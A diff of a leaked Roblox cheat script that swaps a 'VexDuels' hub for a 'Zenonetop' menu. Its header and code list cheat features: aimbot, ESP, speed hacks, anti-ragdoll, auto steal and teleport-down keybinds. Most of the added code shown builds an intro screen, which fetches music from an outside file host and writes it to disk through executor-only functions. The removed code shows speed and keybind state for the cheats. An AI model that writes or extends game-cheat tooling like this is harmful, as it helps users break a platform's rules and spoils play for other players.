@@ -1,12774 +1,11174 @@
---- leaked by https://discord.gg/nN2v7GbjNu
 --[[
-  VEX DUELS — VexUI shell
-  Replaces the old UI with the glass / clear VexUI design while keeping
-  Spd, Keybinds, Enabled flags, VisualSetters, and all existing _G hooks
-  so runtime modules continue to work.
+ ZENONETOP — Full Menu
+ Tab 1 Player: Anti Gummy/Ragdoll/Paintball/Boogie + Speed 3-mode (Vis S2 loop)
+ + Tool Aimbot + Drop Jump/Stand + Insta V1/V2 + TP Down keybinds
+ Tab 2 ESP: Player ESP + Tracker + Anti Lag (Vis logic)
+ Tab 3 Settings: Mobile 3-mode buttons, Lock/Unlock, shape Box/Round/Square,
+ per-button size +/-, Reset Mobile / Reset All
+ Close menu: nút − | Open: mini kéo được | NO keybind to open/close
 ]]
 
-    function LPH_NO_VIRTUALIZE(f) return f end;
-]])();
-
 repeat task.wait() until game:IsLoaded()
+local Players = game:GetService("Players")
+local UIS = game:GetService("UserInputService")
+local TS = game:GetService("TweenService")
+local RS = game:GetService("RunService")
+local Lighting = game:GetService("Lighting")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local HttpService = game:GetService("HttpService")
 
-local Players          = game:GetService("Players")
-local RunService       = game:GetService("RunService")
-local UserInputService = game:GetService("UserInputService")
-local TweenService     = game:GetService("TweenService")
-local TextService      = game:GetService("TextService")
-local SoundService     = game:GetService("SoundService")
-local Lighting         = game:GetService("Lighting")
-local HttpService      = game:GetService("HttpService")
-local StatsService     = game:GetService("Stats")
-local LocalPlayer      = Players.LocalPlayer
+local LP = Players.LocalPlayer
+if not LP then
+	repeat task.wait() until Players.LocalPlayer
+	LP = Players.LocalPlayer
+end
+local PlayerGui = LP:WaitForChild("PlayerGui", 30) or LP:FindFirstChild("PlayerGui") or game:GetService("CoreGui")
 
--- ─── generation / cleanup (keeps old runtime modules from stacking) ───────────
-_G._VexDuelsGen = (_G._VexDuelsGen or 0) + 1
-local HUB_GEN = _G._VexDuelsGen
-local function hubStale() return _G._VexDuelsGen ~= HUB_GEN end
+pcall(function()
+	for _, n in ipairs({
+ "ZenonetopHubFullMenu", "ZenonetopHubFullMini", "ZenonetopHubModeBar", "ZenonetopHubActionButtons", "ZenonetopIntro", "ZenonetopHubIntro",
+	}) do
+ local g = PlayerGui:FindFirstChild(n)
+ if g then g:Destroy() end
+	end
+end)
 
+----------------------------------------------------------------
+-- ZENONETOP.CC INTRO (red/black/white, music + skip)
+----------------------------------------------------------------
 do
-    for _, name in ipairs({
-        "_VexDuelsAutoSpeedRuntime", "_VexDuelsAntiRagdollRuntime", "_VexDuelsAutoStealRuntime",
-        "_VexDuelsAnimPackRuntime", "_VexDuelsBatAimbotRuntime",
-        "_VexDuelsDropRuntime", "_VexDuelsTPDownRuntime", "_VexDuelsCountersRuntime",
-        "_VexDuelsGuardsRuntime", "_VexDuelsAutoPathRuntime", "_VexDuelsVisualRuntime",
-        "_VexDuelsBodyLockRuntime", "_VexDuelsAvatarESPRuntime", "_VexDuelsRagdollCDRuntime",
-        "_VexDuelsKickWarningRuntime",
-        "_VexDuelsAutoSaveRuntime", "_VexDuelsCosmeticsRuntime", "_VexDuelsSkinGalleryRuntime",
-    }) do
-        local rt = _G[name]
-        if type(rt) == "table" and type(rt.Destroy) == "function" then pcall(rt.Destroy) end
-    end
-    if _G._VexDuelsResetPanels then pcall(_G._VexDuelsResetPanels) end
+	local TweenService = TS
+	local SoundService = game:GetService("SoundService")
+	--============================================================
+	-- INTRO SETTINGS
+	--============================================================
 
-    local parents = {}
-    pcall(function() if type(gethui) == "function" then parents[#parents + 1] = gethui() end end)
-    pcall(function() parents[#parents + 1] = game:GetService("CoreGui") end)
-    pcall(function() parents[#parents + 1] = LocalPlayer:FindFirstChild("PlayerGui") end)
-    local EXACT = {
-        VexDuelsGUI = true, VexDuelsLoadIntro = true, VexDuelsAvatarESP = true,
-        VezyMobileButtons = true, VexWordmarkBanner = true, VexUI = true,
-        KawatanAvatarCatalog = true,
-    }
-    for _, parent in ipairs(parents) do
-        if parent then
-            for _, ch in ipairs(parent:GetChildren()) do
-                if EXACT[ch.Name] or ch.Name:sub(1, 13) == "VexDuelsPanel" then
-                    pcall(function() ch:Destroy() end)
-                end
-            end
-        end
-    end
-    pcall(function()
-        local b = Lighting:FindFirstChild("VexDuelsLoadIntroBlur")
-        if b then b:Destroy() end
-        local d = Lighting:FindFirstChild("VexDOF")
-        if d then d:Destroy() end
-    end)
-    pcall(function()
-        local cam = workspace.CurrentCamera
-        if cam then
-            local p = cam:FindFirstChild("VexBlurPart")
-            if p then p:Destroy() end
-        end
-    end)
+	local MUSIC_URL = "https://files.catbox.moe/qhpfe5.mp3"
+	local MUSIC_FILE = "ShadowVS_Music.mp3"
+	local MUSIC_VOLUME = 0.75
+	local BPM = 100
+	local BEAT = 60 / BPM
+	local BACKGROUND_ID = "rbxassetid://77503307528071"
+
+	--============================================================
+	-- INTRO STATE
+	--============================================================
+
+	local introActive = true
+	local introFinished = false
+	local introSound = nil
+	local introGui = nil
+
+	--============================================================
+	-- SHOW INTRO FIRST
+	--============================================================
+
+	local function createIntro()
+	    -- Clean old intro
+	    for _, name in ipairs({"ZenonetopIntro"}) do
+	        local old = PlayerGui:FindFirstChild(name)
+	        if old then old:Destroy() end
+	    end
+
+	    introGui = Instance.new("ScreenGui")
+	    introGui.Name = "ZenonetopIntro"
+	    introGui.IgnoreGuiInset = true
+	    introGui.ResetOnSpawn = false
+	    introGui.DisplayOrder = 999999
+	    introGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+	    introGui.Parent = PlayerGui
+
+	    -- Background (Black)
+	    local background = Instance.new("Frame", introGui)
+	    background.Size = UDim2.fromScale(1, 1)
+	    background.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	    background.BorderSizePixel = 0
+	    background.ClipsDescendants = true
+
+	    -- Background Image
+	    local bgImage = Instance.new("ImageLabel", background)
+	    bgImage.AnchorPoint = Vector2.new(0.5, 0.5)
+	    bgImage.Position = UDim2.fromScale(0.5, 0.5)
+	    bgImage.Size = UDim2.fromScale(1.08, 1.08)
+	    bgImage.BackgroundTransparency = 1
+	    bgImage.Image = BACKGROUND_ID
+	    bgImage.ImageTransparency = 1
+	    bgImage.ScaleType = Enum.ScaleType.Crop
+	    bgImage.ZIndex = 1
+
+	    -- Dark Overlay
+	    local dark = Instance.new("Frame", background)
+	    dark.Size = UDim2.fromScale(1, 1)
+	    dark.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	    dark.BackgroundTransparency = 0.35
+	    dark.BorderSizePixel = 0
+	    dark.ZIndex = 2
+
+	    -- Skip Button
+	    local skip = Instance.new("TextButton", introGui)
+	    skip.AnchorPoint = Vector2.new(1, 0)
+	    skip.Position = UDim2.new(1, -14, 0, 14)
+	    skip.Size = UDim2.fromOffset(105, 36)
+	    skip.BackgroundColor3 = Color3.fromRGB(20, 0, 0)
+	    skip.BackgroundTransparency = 0.15
+	    skip.BorderSizePixel = 0
+	    skip.Text = "SKIP INTRO"
+	    skip.TextColor3 = Color3.fromRGB(255, 255, 255)
+	    skip.TextSize = 12
+	    skip.Font = Enum.Font.GothamBold
+	    skip.AutoButtonColor = false
+	    skip.ZIndex = 500
+
+	    local skipCorner = Instance.new("UICorner", skip)
+	    skipCorner.CornerRadius = UDim.new(0, 7)
+
+	    local skipStroke = Instance.new("UIStroke", skip)
+	    skipStroke.Color = Color3.fromRGB(255, 0, 0)
+	    skipStroke.Transparency = 0.5
+	    skipStroke.Thickness = 1
+
+	    -- Flash (Red)
+	    local flash = Instance.new("Frame", introGui)
+	    flash.Size = UDim2.fromScale(1, 1)
+	    flash.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+	    flash.BackgroundTransparency = 1
+	    flash.BorderSizePixel = 0
+	    flash.ZIndex = 400
+
+	    -- Main Title - "Zenonetop" (RED)
+	    local introTitle = Instance.new("TextLabel", background)
+	    introTitle.AnchorPoint = Vector2.new(0.5, 0.5)
+	    introTitle.Position = UDim2.fromScale(0.5, 0.47)
+	    introTitle.Size = UDim2.fromScale(1.1, 0.22)
+	    introTitle.BackgroundTransparency = 1
+	    introTitle.Text = "Zenonetop"
+	    introTitle.TextColor3 = Color3.fromRGB(255, 0, 0)
+	    introTitle.TextTransparency = 1
+	    introTitle.TextScaled = true
+	    introTitle.Font = Enum.Font.GothamBlack
+	    introTitle.ZIndex = 20
+
+	    local titleStroke = Instance.new("UIStroke", introTitle)
+	    titleStroke.Color = Color3.fromRGB(0, 0, 0)
+	    titleStroke.Thickness = 3
+	    titleStroke.Transparency = 1
+
+	    -- Subtitle - "cc" (WHITE)
+	    local introSubtitle = Instance.new("TextLabel", background)
+	    introSubtitle.AnchorPoint = Vector2.new(0.5, 0.5)
+	    introSubtitle.Position = UDim2.fromScale(0.5, 0.57)
+	    introSubtitle.Size = UDim2.fromScale(0.4, 0.08)
+	    introSubtitle.BackgroundTransparency = 1
+	    introSubtitle.Text = "cc"
+	    introSubtitle.TextColor3 = Color3.fromRGB(255, 255, 255)
+	    introSubtitle.TextTransparency = 1
+	    introSubtitle.TextScaled = true
+	    introSubtitle.Font = Enum.Font.GothamBold
+	    introSubtitle.ZIndex = 20
+
+	    -- Red Accent Line
+	    local accentLine = Instance.new("Frame", background)
+	    accentLine.AnchorPoint = Vector2.new(0.5, 0.5)
+	    accentLine.Position = UDim2.fromScale(0.5, 0.52)
+	    accentLine.Size = UDim2.fromScale(0, 0.003)
+	    accentLine.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+	    accentLine.BackgroundTransparency = 1
+	    accentLine.BorderSizePixel = 0
+	    accentLine.ZIndex = 15
+
+	    -- Music Loader
+	    local function loadMusic()
+	        local asset
+	        pcall(function()
+	            if isfile and isfile(MUSIC_FILE) then
+	                asset = getcustomasset(MUSIC_FILE)
+	            end
+	        end)
+	        if not asset then
+	            local success, data = pcall(function()
+	                return game:HttpGet(MUSIC_URL)
+	            end)
+	            if success and data and #data > 1000 then
+	                pcall(function()
+	                    writefile(MUSIC_FILE, data)
+	                end)
+	                pcall(function()
+	                    asset = getcustomasset(MUSIC_FILE)
+	                end)
+	            end
+	        end
+	        return asset
+	    end
+
+	    -- Play Music
+	    task.spawn(function()
+	        local asset = loadMusic()
+	        if not asset or not introActive then return end
+	        introSound = Instance.new("Sound")
+	        introSound.Name = "ZenonetopIntroMusic"
+	        introSound.SoundId = asset
+	        introSound.Volume = MUSIC_VOLUME
+	        introSound.Looped = false
+	        introSound.Parent = SoundService
+	        pcall(function() introSound:Play() end)
+	    end)
+
+	    -- Finish Intro
+	    local function finishIntro()
+	        if introFinished then return end
+	        introFinished = true
+	        introActive = false
+        
+	        if introSound then
+	            pcall(function()
+	                TweenService:Create(introSound, TweenInfo.new(0.35), { Volume = 0 }):Play()
+	            end)
+	            task.delay(0.4, function()
+	                pcall(function()
+	                    introSound:Stop()
+	                    introSound:Destroy()
+	                end)
+	            end)
+	        end
+        
+	        pcall(function() introGui:Destroy() end)
+	    end
+
+	    -- Skip
+	    skip.MouseButton1Click:Connect(finishIntro)
+
+	    -- Skip Hover
+	    skip.MouseEnter:Connect(function()
+	        TweenService:Create(skip, TweenInfo.new(0.12), {
+	            BackgroundColor3 = Color3.fromRGB(60, 0, 0)
+	        }):Play()
+	    end)
+	    skip.MouseLeave:Connect(function()
+	        TweenService:Create(skip, TweenInfo.new(0.12), {
+	            BackgroundColor3 = Color3.fromRGB(20, 0, 0)
+	        }):Play()
+	    end)
+
+	    -- Background Image Fade In
+	    TweenService:Create(bgImage, TweenInfo.new(1.1, Enum.EasingStyle.Quint, Enum.EasingDirection.Out), {
+	        ImageTransparency = 0
+	    }):Play()
+
+	    -- Slow Zoom
+	    TweenService:Create(bgImage, TweenInfo.new(18, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+	        Size = UDim2.fromScale(1.18, 1.18)
+	    }):Play()
+
+	    -- Beat Flash (Red)
+	    task.spawn(function()
+	        while introActive and introGui.Parent do
+	            flash.BackgroundTransparency = 0.75
+	            TweenService:Create(flash, TweenInfo.new(0.12, Enum.EasingStyle.Quint, Enum.EasingDirection.Out), {
+	                BackgroundTransparency = 1
+	            }):Play()
+	            task.wait(BEAT)
+	        end
+	    end)
+
+	    -- Title
+	    task.wait(1.5)
+	    if not introActive then return end
+
+	    TweenService:Create(introTitle, TweenInfo.new(0.7, Enum.EasingStyle.Quint, Enum.EasingDirection.Out), {
+	        Size = UDim2.fromScale(0.9, 0.18),
+	        TextTransparency = 0
+	    }):Play()
+
+	    TweenService:Create(titleStroke, TweenInfo.new(0.5), {
+	        Transparency = 0
+	    }):Play()
+
+	    TweenService:Create(accentLine, TweenInfo.new(0.6, Enum.EasingStyle.Quint, Enum.EasingDirection.Out), {
+	        Size = UDim2.fromScale(0.3, 0.003),
+	        BackgroundTransparency = 0
+	    }):Play()
+
+	    -- Title Shake
+	    task.wait(1)
+	    for i = 1, 18 do
+	        if not introActive then return end
+	        introTitle.Position = UDim2.fromScale(
+	            0.5 + math.random(-8, 8) / 1000,
+	            0.47 + math.random(-8, 8) / 1000
+	        )
+	        task.wait(0.025)
+	    end
+	    introTitle.Position = UDim2.fromScale(0.5, 0.47)
+
+	    -- Subtitle
+	    TweenService:Create(introSubtitle, TweenInfo.new(0.6, Enum.EasingStyle.Quint, Enum.EasingDirection.Out), {
+	        TextTransparency = 0
+	    }):Play()
+
+	    -- Hold
+	    task.wait(7)
+	    if not introActive then return end
+
+	    -- Final Beat Flashes
+	    for i = 1, 14 do
+	        if not introActive then return end
+	        flash.BackgroundTransparency = 0
+	        task.wait(0.025)
+	        flash.BackgroundTransparency = 1
+	        task.wait(0.065)
+	    end
+
+	    -- Extra Hold
+	    task.wait(2)
+	    if not introActive then return end
+
+	    -- Title Fade
+	    TweenService:Create(introTitle, TweenInfo.new(1.2, Enum.EasingStyle.Quint, Enum.EasingDirection.In), {
+	        TextTransparency = 1
+	    }):Play()
+	    TweenService:Create(introSubtitle, TweenInfo.new(1, Enum.EasingStyle.Quint, Enum.EasingDirection.In), {
+	        TextTransparency = 1
+	    }):Play()
+	    TweenService:Create(titleStroke, TweenInfo.new(1), {
+	        Transparency = 1
+	    }):Play()
+	    TweenService:Create(accentLine, TweenInfo.new(0.8, Enum.EasingStyle.Quint, Enum.EasingDirection.In), {
+	        BackgroundTransparency = 1
+	    }):Play()
+
+	    -- Image Fade
+	    TweenService:Create(bgImage, TweenInfo.new(1.5, Enum.EasingStyle.Quint, Enum.EasingDirection.In), {
+	        ImageTransparency = 1
+	    }):Play()
+	    TweenService:Create(dark, TweenInfo.new(1.5), {
+	        BackgroundTransparency = 1
+	    }):Play()
+
+	    -- Music Fade
+	    if introSound and introSound.Parent then
+	        TweenService:Create(introSound, TweenInfo.new(1.5, Enum.EasingStyle.Quint, Enum.EasingDirection.In), {
+	            Volume = 0
+	        }):Play()
+	    end
+
+	    -- Final Black Fade
+	    local finalFade = Instance.new("Frame", introGui)
+	    finalFade.Size = UDim2.fromScale(1, 1)
+	    finalFade.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	    finalFade.BackgroundTransparency = 1
+	    finalFade.BorderSizePixel = 0
+	    finalFade.ZIndex = 1000
+
+	    TweenService:Create(finalFade, TweenInfo.new(1.5, Enum.EasingStyle.Quint, Enum.EasingDirection.In), {
+	        BackgroundTransparency = 0
+	    }):Play()
+
+	    task.wait(1.6)
+	    finishIntro()
+	end
+
+	--============================================================
+	-- START INTRO
+	--============================================================
+
+	task.spawn(function()
+		pcall(createIntro)
+	end)
 end
 
--- ─── device ──────────────────────────────────────────────────────────────────
-local _cam = workspace.CurrentCamera
-local _vp = _cam and _cam.ViewportSize or Vector2.new(1280, 720)
-local _shortSide = math.min(_vp.X, _vp.Y)
-local _longSide  = math.max(_vp.X, _vp.Y)
-local isMobile = UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled
-local isTablet = isMobile and (_shortSide >= 700 or _longSide >= 1100)
-local DEVICE_UI_SCALE = 1.0
-if isMobile then DEVICE_UI_SCALE = isTablet and 0.85 or 0.72 end
-_G._VexDuelsDeviceScale = DEVICE_UI_SCALE
-local function getMobileOptimized(pc, mobile)
-    if isMobile and not isTablet then return mobile end
-    return pc
-end
 
--- ─── core speed / keybind state (preserved from original) ────────────────────
-local NORMAL_SPEED = 60
-local CARRY_SPEED  = 29
-local LAGGER_SPEED = 50
-_G._BASE_NORMAL = NORMAL_SPEED
-_G._BASE_CARRY  = CARRY_SPEED
-
-local Keybinds = {
-    AutoBat        = Enum.KeyCode.Unknown,
-    SpeedToggle    = Enum.KeyCode.Unknown,
-    LaggerToggle   = Enum.KeyCode.Unknown,
-    InfiniteJump   = Enum.KeyCode.Unknown,
-    UIToggle       = Enum.KeyCode.RightShift,
-    DropBrainrot   = Enum.KeyCode.Unknown,
-    TPDown         = Enum.KeyCode.Unknown,
-    AntiDie        = Enum.KeyCode.Unknown,
-    InstaReset     = Enum.KeyCode.Unknown,
-    LaggerSpeed    = Enum.KeyCode.Unknown,
-    DesyncSpeed    = Enum.KeyCode.Unknown,
-    NormalSpeed    = Enum.KeyCode.Unknown,
-    AutoLeft       = Enum.KeyCode.Unknown,
-    AutoRight      = Enum.KeyCode.Unknown,
+----------------------------------------------------------------
+-- COLORS / STATE
+----------------------------------------------------------------
+local C = {
+	-- Empire-style palette
+	bg = Color3.fromRGB(12, 12, 16), bg2 = Color3.fromRGB(18, 18, 24),
+	card = Color3.fromRGB(24, 24, 32), stroke = Color3.fromRGB(60, 60, 80),
+	accent = Color3.fromRGB(255, 20, 147), text = Color3.fromRGB(255, 255, 255),
+	textDim = Color3.fromRGB(160, 160, 180), on = Color3.fromRGB(60, 220, 110),
+	off = Color3.fromRGB(40, 40, 52), box = Color3.fromRGB(32, 32, 44),
+	danger = Color3.fromRGB(220, 70, 90),
+	modeOnBg = Color3.fromRGB(255, 20, 147), modeOnTxt = Color3.fromRGB(255, 255, 255),
+	modeOffBg = Color3.fromRGB(255, 255, 255), modeOffTxt = Color3.fromRGB(25, 25, 30),
+	btnOn = Color3.fromRGB(50, 210, 100), -- xanh khi ON (Empire style)
+	btnOff = Color3.fromRGB(16, 16, 22),
 }
 
-local function _kbActionName(k)
-    local pretty = {
-        AutoBat="Bat Aimbot", SpeedToggle="Carry Mode", LaggerToggle="Lagger Mode",
-        InfiniteJump="Infinite Jump", UIToggle="UI Toggle", DropBrainrot="Drop Brainrot",
-        TPDown="TP Down", LaggerSpeed="Lagger Speed", DesyncSpeed="Custom Speed",
-        NormalSpeed="Normal Speed", AntiDie="Anti Die", InstaReset="Insta Reset",
-        AutoLeft="Auto Left", AutoRight="Auto Right",
-    }
-    return pretty[k] or k
-end
-local function _kbConflict(kc, selfKey)
-    if not kc or kc == Enum.KeyCode.Unknown then return nil end
-    for k, v in pairs(Keybinds) do
-        if k ~= selfKey and v == kc then return _kbActionName(k) end
-    end
-    return nil
-end
-_G._AdaptKeybindConflict = _kbConflict
-
-local GAMEPAD_TYPES = {
-    [Enum.UserInputType.Gamepad1] = true, [Enum.UserInputType.Gamepad2] = true,
-    [Enum.UserInputType.Gamepad3] = true, [Enum.UserInputType.Gamepad4] = true,
-}
-local function _isGamepadInput(input)
-    return input ~= nil and GAMEPAD_TYPES[input.UserInputType] == true
-end
-local function _isBindableInput(input)
-    if input == nil then return false end
-    return input.UserInputType == Enum.UserInputType.Keyboard or _isGamepadInput(input)
-end
-_G._VexDuelsIsGamepadInput = _isGamepadInput
-_G._VexDuelsIsBindableInput = _isBindableInput
-
-local GAMEPAD_LABELS = {
-    ButtonA = "A (X)", ButtonB = "B (O)", ButtonX = "X (SQ)", ButtonY = "Y (TRI)",
-    ButtonL1 = "LB (L1)", ButtonR1 = "RB (R1)", ButtonL2 = "LT (L2)", ButtonR2 = "RT (R2)",
-    ButtonL3 = "LS (L3)", ButtonR3 = "RS (R3)", ButtonStart = "Start", ButtonSelect = "Select",
-    DPadLeft = "D-Left", DPadRight = "D-Right", DPadUp = "D-Up", DPadDown = "D-Down",
-}
-local function _keyName(kc)
-    if typeof(kc) ~= "EnumItem" or kc == Enum.KeyCode.Unknown then return "None" end
-    return GAMEPAD_LABELS[kc.Name] or kc.Name
-end
-_G._VexDuelsKeyName = _keyName
-
-local STEAL_DURATION_FIXED = 1.20
-local Settings = {
-    AutoStealEnabled = true,
-    StealRadius      = 62,
-    StealDuration    = STEAL_DURATION_FIXED,
-}
-local Values = {
-    STEAL_RADIUS   = 62,
-    STEAL_DURATION = STEAL_DURATION_FIXED,
-}
-local Enabled = {
-    AntiRagdoll = false, AutoSteal = false, InfiniteJump = false,
-    ShinyGraphics = false, Optimizer = false, Unwalk = false, RemoveAccessories = false,
-}
-local VisualSetters = {}
-_G._VexDuelsKeyCaptureUntil = 0
-_G._VexDuelsBeginKeyCapture = function()
-    _G._VexDuelsKeyCapture = true
-    _G._VexDuelsKeyCaptureUntil = tick() + 0.35
-end
-_G._VexDuelsEndKeyCapture = function()
-    _G._VexDuelsKeyCapture = false
-    _G._VexDuelsKeyCaptureUntil = tick() + 0.25
-end
-_G._VexDuelsKeyCaptureActive = function()
-    return _G._VexDuelsKeyCapture == true
-        or (tonumber(_G._VexDuelsKeyCaptureUntil) or 0) > tick()
-end
-
--- Spd system (identical API to original)
-local Spd = { family = "normal", carry = false }
-_G._VexDuelsSpd = Spd
-Spd.Refresh = function() end
-
-function Spd.Values()
-    if Spd.family == "lagger" then
-        return tonumber(_G.LaggerSpeed_Normal) or 50, tonumber(_G.LaggerSpeed_Carry) or 25
-    elseif Spd.family == "custom" then
-        return tonumber(_G.DesyncSpeed_Normal) or 65, tonumber(_G.DesyncSpeed_Carry) or 33
-    end
-    return tonumber(_G.NormalSpeed_Normal) or 60, tonumber(_G.NormalSpeed_Carry) or 29
-end
-
-function Spd.SetProfile(family, carrying)
-    if family == "desync" then family = "custom" end
-    Spd.family = (family == "lagger" or family == "custom") and family or "normal"
-    Spd.carry  = carrying and true or false
-    local char = LocalPlayer and LocalPlayer.Character
-    local hum  = char and char:FindFirstChildOfClass("Humanoid")
-    local root = char and char:FindFirstChild("HumanoidRootPart")
-    if hum then hum.PlatformStand = false; hum.AutoRotate = true end
-    if root then root.AssemblyAngularVelocity = Vector3.zero end
-    Spd.Refresh()
-    if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-end
-
-function Spd.Method()
-    return (_G._VynxSpeedMethod == "V2") and "V2" or "V1"
-end
-
-function Spd.Carry()
-    _G._VynxCarryUserOverride = true
-    if Spd.Method() == "V2" then
-        return Spd.SetProfile(Spd.family, not Spd.carry)
-    end
-    if Spd.family ~= "normal" then
-        return Spd.SetProfile("normal", true)
-    end
-    return Spd.SetProfile("normal", not Spd.carry)
-end
-
-function Spd.Family(fam)
-    _G._VynxCarryUserOverride = true
-    if Spd.Method() == "V2" then
-        if Spd.family == fam then
-            return Spd.SetProfile("normal", false)
-        end
-        return Spd.SetProfile(fam, false)
-    end
-    if Spd.family ~= fam then
-        return Spd.SetProfile(fam, Spd.carry)
-    end
-    return Spd.SetProfile(fam, not Spd.carry)
-end
-function Spd.Lagger() return Spd.Family("lagger") end
-function Spd.Custom() return Spd.Family("custom") end
-function Spd.Normal()
-    _G._VynxCarryUserOverride = true
-    if Spd.Method() == "V2" then
-        return Spd.SetProfile(Spd.family, not Spd.carry)
-    end
-    if Spd.family ~= "normal" then
-        return Spd.SetProfile("normal", Spd.carry)
-    end
-    return Spd.SetProfile("normal", not Spd.carry)
-end
-function Spd.Button(fam, wantCarry)
-    _G._VynxCarryUserOverride = true
-    if fam == "desync" then fam = "custom" end
-    wantCarry = wantCarry and true or false
-    if Spd.family == fam and Spd.carry == wantCarry
-       and not (fam == "normal" and not wantCarry) then
-        return Spd.SetProfile("normal", false)
-    end
-    return Spd.SetProfile(fam, wantCarry)
-end
-
-_G._VexDuelsSetSpeedProfile = Spd.SetProfile
-_G._VexDuelsToggleCarry     = Spd.Carry
-_G._VexDuelsToggleLagger    = Spd.Lagger
-_G._VexDuelsToggleCustom    = Spd.Custom
-_G._VexDuelsToggleDesync    = Spd.Custom
-_G._VexDuelsToggleNormal    = Spd.Normal
-_G._VexDuelsSpeedButton     = Spd.Button
-
-_G._VexDuelsGetSpeed = function()
-    local aimbot = _G._VexDuelsGetAimbotSpeed and _G._VexDuelsGetAimbotSpeed()
-    if aimbot then return aimbot end
-    local n, c = Spd.Values()
-    return Spd.carry and c or n
-end
-_G._VexDuelsAutoPathActive = function() return false end
-
--- defaults that runtime modules expect
-_G._VezyBatAimbotSpeed       = _G._VezyBatAimbotSpeed or 58
-_G._VezyBatAimbotSpeedLagger = _G._VezyBatAimbotSpeedLagger or 40
-_G._VezyBatAimbotSpeedCustom = _G._VezyBatAimbotSpeedCustom or 58
-_G._VezyBatAimbotMode        = _G._VezyBatAimbotMode or "new"
-_G._VezyBatAimbotOn          = _G._VezyBatAimbotOn or false
-_G._VezyCustomFOV            = _G._VezyCustomFOV or 120
-_G._VezyStretchFOV           = _G._VezyStretchFOV or 120
-_G._VezyCustomSkyMode        = _G._VezyCustomSkyMode or "Off"
-_G._VezyJumpMode             = _G._VezyJumpMode or "Hold"
-_G._VynxDropType             = _G._VynxDropType or "Jump Drop"
-_G._VynxRagdollMode          = _G._VynxRagdollMode or "V2"
-_G._VynxAutoStealMode        = _G._VynxAutoStealMode or "Normal"
-_G._VynxAutoGrabPause        = _G._VynxAutoGrabPause or 75
-_G._VynxSpeedMethod          = (_G._VynxSpeedMethod == "V2") and "V2" or "V1"
-_G._VynxMirrorTPDown         = _G._VynxMirrorTPDown ~= false
-_G._VynxAutoTPDownEnabled    = _G._VynxAutoTPDownEnabled or false
-_G._VynxAutoTPDownHeightTrigger = _G._VynxAutoTPDownHeightTrigger or 20
-_G._VynxMobileBtnScale       = _G._VynxMobileBtnScale or 1.20
-_G._VynxInstaResetKey        = _G._VynxInstaResetKey
-_G.NormalSpeed_Normal = _G.NormalSpeed_Normal or 60
-_G.NormalSpeed_Carry  = _G.NormalSpeed_Carry  or 29
-_G.LaggerSpeed_Normal = _G.LaggerSpeed_Normal or 50
-_G.LaggerSpeed_Carry  = _G.LaggerSpeed_Carry  or 25
-_G.DesyncSpeed_Normal = _G.DesyncSpeed_Normal or 65
-_G.DesyncSpeed_Carry  = _G.DesyncSpeed_Carry  or 33
-_G.NormalSpeedActive = false
-_G.LaggerSpeedActive = false
-_G.DesyncSpeedActive = false
-_G._VynxStealRadiusNormal = _G._VynxStealRadiusNormal or 62
-_G._VynxStealRadiusSemi   = _G._VynxStealRadiusSemi or 8.7
-
-local autoBatToggled, autoSwingEnabled = false, false
-local harderHitAnimEnabled, medusaCounterEnabled = false, false
-local desyncEnabled, stretchRezEnabled = false, false
-local noCamCollisionEnabled, ultraModeEnabled = false, false
-local fastestStealEnabled = false
-local brainrotReturnLeftEnabled, brainrotReturnRightEnabled = false, false
-
-local function _noop() end
-local startAutoSteal, stopAutoSteal = _noop, _noop
-local startAntiRagdoll, stopAntiRagdoll = _noop, _noop
-local startInfiniteJump, stopInfiniteJump = _noop, _noop
-local startUnwalk, stopUnwalk = _noop, _noop
-local startRemoveAccessories, stopRemoveAccessories = _noop, _noop
-local enableOptimizer, disableOptimizer = _noop, _noop
-local enableUltraMode, disableUltraMode = _noop, _noop
-local enableNoCameraCollision, disableNoCameraCollision = _noop, _noop
-local setupMedusaCounter, stopMedusaCounter = _noop, _noop
-local startHarderHitAnim, stopHarderHitAnim = _noop, _noop
-local runDropBrainrot, refreshMyPlotSide = _noop, _noop
-_G.VezyStartBatAimbot = _G.VezyStartBatAimbot or _noop
-_G.VezyStopBatAimbot  = _G.VezyStopBatAimbot or _noop
-_G.VezyEnableInfJump  = _G.VezyEnableInfJump or _noop
-_G.VezyDisableInfJump = _G.VezyDisableInfJump or _noop
-_G.KRIXSaveNow        = _G.KRIXSaveNow or _noop
-_G.KRIXSaveNowInstant = _G.KRIXSaveNowInstant or _noop
-
--- ═══════════════════════════════════════════════════════════════════════════════
--- VEX UI SHELL (glass design from VexUI.lua)
--- ═══════════════════════════════════════════════════════════════════════════════
-
-local GUI_NAME = "VexUI"
-local BLUR_PART_NAME = "VexBlurPart"
-local DOF_NAME = "VexDOF"
-local BLUR_DEPTH = 1
-local BLUR_TRANSPARENCY = 0.98
-local BLUR_INSET = 6
-local WINDOW_WIDTH = 300
-local WINDOW_HEIGHT = 400
-local HEADER_HEIGHT = 52
-local FOOTER_HEIGHT = 26
-local TAB_COUNT = 5
-local GLASS_TRANSPARENCY = 0.22
-local SHADOW_IMAGE = "rbxassetid://6014261993"
-
-local FAST   = TweenInfo.new(0.15, Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
-local MEDIUM = TweenInfo.new(0.3, Enum.EasingStyle.Quint, Enum.EasingDirection.Out)
-local POP    = TweenInfo.new(0.35, Enum.EasingStyle.Back, Enum.EasingDirection.Out)
-
-local THEME = {
-    accent     = Color3.fromRGB(240, 240, 240),
-    accentDark = Color3.fromRGB(150, 150, 150),
-    row        = Color3.fromRGB(26, 26, 26),
-    field      = Color3.fromRGB(38, 38, 38),
-    stroke     = Color3.fromRGB(78, 78, 78),
-    text       = Color3.fromRGB(245, 245, 245),
-    subText    = Color3.fromRGB(138, 138, 138),
-    switchOff  = Color3.fromRGB(58, 58, 58),
-}
-local SOLID = {
-    background = Color3.fromRGB(12, 12, 12),
-    transparency = 0.02,
-    row = Color3.fromRGB(22, 22, 22),
-    rowTransparency = 0.1,
-}
-
-local ACC = THEME.accent
-_G._VexDuelsAccent = ACC
-
-local Vex = {
-    clearMode = true,
-    glassFrames = {},
-    shades = {},
-    rows = {},
-    modeListeners = {},
-    config = {},
